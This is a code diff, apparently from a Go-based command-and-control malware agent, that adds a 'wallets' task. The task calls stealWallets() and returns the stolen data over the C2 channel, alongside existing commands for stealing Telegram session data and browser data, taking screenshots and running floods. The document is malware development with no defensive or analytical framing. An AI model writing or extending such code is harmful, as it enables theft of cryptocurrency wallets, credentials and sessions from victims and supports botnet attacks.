@@ -399,6 +399,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload = floodStop()
 	case "flood_status":
 		payload = floodStatus()
+	case "wallets":
+		payload, herr = "wallets", error(nil)
 	case "browsers":
 		payload, herr = "browsers", error(nil) // части шлёт общая ветка
 	case "steal":
@@ -421,7 +423,7 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
-	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" {
+	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" {
 		var parts []string
 		var perr error
 		switch t.Cmd {
@@ -429,6 +431,8 @@ func (a *Agent) handle(t *c2.Task) {
 			parts, perr = shotParts()
 		case "steal":
 			parts, perr = stealTdata(true)
+		case "wallets":
+			parts, perr = stealWallets()
 		default:
 			parts, perr = stealBrowsers()
 		}
